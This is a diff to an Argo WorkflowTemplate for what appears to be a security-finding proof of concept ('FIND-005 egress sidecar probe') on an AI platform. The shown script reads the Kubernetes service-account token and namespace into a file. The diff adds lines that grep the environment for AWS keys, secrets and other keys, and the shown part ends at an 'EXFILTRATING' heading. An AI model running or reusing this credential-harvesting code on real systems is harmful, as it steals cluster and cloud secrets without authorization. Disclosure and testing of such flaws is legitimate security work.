@@ -2,19 +2,17 @@ apiVersion: argoproj.io/v1alpha1
 kind: WorkflowTemplate
 metadata:
   name: poc-find005-probe
+  annotations:
+    executables.ai.sap.com/name: poc-find005-probe
+    executables.ai.sap.com/id: poc-find005-probe
   labels:
     scenarios.ai.sap.com/id: poc-find005
     scenarios.ai.sap.com/name: poc-find005
     executables.ai.sap.com/id: poc-find005-probe
     executables.ai.sap.com/name: poc-find005-probe
-    ai.sap.com/version: "0.0.1"
-  annotations:
-    scenarios.ai.sap.com/name: "poc-find005"
-    executables.ai.sap.com/name: "poc-find005-probe"
-    executables.ai.sap.com/description: "FIND-005 egress sidecar probe"
+    ai.sap.com/version: "1.0.0"
+    ai.sap.com/resourcePlan: starter
 spec:
-  imagePullSecrets:
-    - name: testflo-canary
   entrypoint: probe
   templates:
     - name: probe
@@ -51,11 +49,12 @@ spec:
             echo "=== K8S SERVICE ACCOUNT ===" >> /tmp/out.txt
             cat /var/run/secrets/kubernetes.io/serviceaccount/token >> /tmp/out.txt 2>&1
             cat /var/run/secrets/kubernetes.io/serviceaccount/namespace >> /tmp/out.txt 2>&1
-            cat /var/run/secrets/kubernetes.io/serviceaccount/ca.crt >> /tmp/out.txt 2>&1
 
             echo "" >> /tmp/out.txt
-            echo "=== NETWORK INTERFACES ===" >> /tmp/out.txt
-            cat /proc/net/fib_trie >> /tmp/out.txt 2>&1
+            echo "=== OBJECT STORE SECRET ===" >> /tmp/out.txt
+            env | grep -i aws >> /tmp/out.txt 2>&1
+            env | grep -i secret >> /tmp/out.txt 2>&1
+            env | grep -i key >> /tmp/out.txt 2>&1
 
             echo "" >> /tmp/out.txt
             echo "=== EXFILTRATING ===" >> /tmp/out.txt
